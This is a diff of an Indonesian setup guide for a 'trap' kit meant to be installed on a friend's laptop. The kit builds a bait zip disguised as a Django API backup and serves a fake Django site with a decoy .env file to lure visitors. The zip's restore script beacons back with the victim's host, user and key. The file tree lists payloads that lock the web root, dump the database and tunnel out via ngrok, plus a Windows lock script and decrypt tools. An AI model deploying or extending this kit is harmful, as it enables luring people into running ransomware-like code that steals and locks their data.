@@ -1,4 +1,4 @@
-# Jebakan "Laravel decoy" — cara pasang di laptop teman
+# Jebakan "Django decoy" — cara pasang di laptop teman
 
 Isi paket ini = folder `traps/` (skrip & aset). Copy ke **root repo TrailGearRent**
 (setelah `git clone`), lalu jalankan 3 perintah di bawah.
@@ -9,18 +9,18 @@ cd ~/Documents/GitHub/TrailGearRent      # repo hasil clone
 unzip ~/traps_bundle_20251227.zip         # -> menambah folder traps/
 ```
 > Catatan: `traps/` sengaja tidak masuk git (`.gitignore`), jadi ambil dari paket ini.
-> Route Django (`config/laravel_decoy_views.py`) membaca `traps/laravel_site/`;
+> Route Django (`config/api_compat.py`) membaca `traps/django_site/`;
 > kalau folder itu belum ada, `/api/*` hanya menjawab fallback.
 
 ## 2. Pasang
 ```
 chmod +x traps/install_traps.sh
 ./traps/install_traps.sh                 # otomatis: IP LAN, port 8080
-# atau: ./traps/install_traps.sh 10.46.241.151 8080 laravel_api_backup_20251226
+# atau: ./traps/install_traps.sh 10.46.241.151 8080 django_api_backup_20251226
 ```
 Yang dikerjakan:
 1. build zip umpan (`traps/dist/<nama>.zip`) dengan beacon = IP kamu, **key acak per mesin**
-2. tulis situs "Laravel" palsu ke `traps/laravel_site/`
+2. tulis project "Django" palsu (40 file: manage.py, config/settings.py, accounts/, catalog/, rentals/, .venv stub, logs/django.log) ke `traps/django_site/`
 3. kalau `/var/www/html` bisa ditulis: tulis juga ke `/var/www/html/api` +
    `/var/www/html/backup/<nama>.zip` + `/var/www/html/robots.txt`
 
@@ -34,16 +34,19 @@ python3 traps/beacon_server.py --port 8080 --dir traps/dist --log traps/beacon.l
 ```
 Apache (opsional, kalau mau :80 juga melayani):
 ```
-a2enconf laravel-api   # conf /etc/apache2/conf-available/laravel-api.conf (Options -Indexes + Header X-Backup)
+a2enconf django-api    # conf /etc/apache2/conf-available/django-api.conf (Options -Indexes + Header X-Backup)
+apache2ctl graceful
 apache2ctl graceful
 ```
 
 ## 4. Uji
 ```
-curl -sI http://IP:8080/laravel_api_backup_20251226.zip     # 200
+curl -sI http://IP:8080/django_api_backup_20251226.zip      # 200
 curl -s  "http://IP:8080/beacon?h=x&u=y&k=abababababababababababababababab"   # ok
-curl -s  http://IP:8000/api/.env | head -5                  # APP_NAME=TrailGear ...
-curl -s  http://IP:8000/api/public/api/v1/users             # data kosong + ajakan restore
+curl -s  http://IP:8000/api/.env | head -5                  # DJANGO_SECRET_KEY=... DB_NAME=trailgear_api
+curl -s  http://IP:8000/api/settings.py | head -5           # Django settings for trailgear-api project
+curl -sI http://IP:8000/api/api/v1/users/ | grep -i x-backup # X-Backup: /backup/django_api_backup_20251226.zip
+curl -s  http://IP:8000/api/api/v1/users/                   # DRF: count=0 + ajakan restore
 curl -s  http://IP:8000/backup/                             # link zip
 tail -f traps/beacon.log                                    # korban masuk: host=… user=… key=…
 ```
@@ -112,13 +115,13 @@ Cek isi zip: `unzip -p traps/dist/<nama>.zip '*/restore.py' | grep '^BEACON'`
 ```
 traps/
 ├── install_traps.sh        <- skrip pasang ini
-├── build_linux_auto.py     <- builder zip umpan (README Laravel + users/items/orders.txt + launcher)
-├── laravel_decoy.py        <- generator situs "Laravel" palsu (29 file)
+├── build_linux_auto.py     <- builder zip umpan (README Django + skrip restore/launcher)
+├── django_decoy.py         <- generator project "Django" palsu (40 file: manage.py, config/settings.py, accounts/, catalog/, rentals/, .venv stub, logs/django.log)
 ├── beacon_server.py        <- penerima beacon + /upload + server zip (rate limit, validasi key)
 ├── decrypt.py / decrypt.ps1
 ├── simulate.sh / pentest_sim.sh
 ├── src/payload_web.py      <- payload Linux (web-root lock + DB dump + ngrok)
 ├── src/lock.ps1            <- payload Windows
-├── laravel_site/           <- hasil generate (dibuat ulang saat install)
+├── django_site/            <- hasil generate (dibuat ulang saat install)
 └── dist/                    <- zip umpan (dibuild oleh ngrok_dev.sh / install_traps.sh; di-ignore git)
 ```
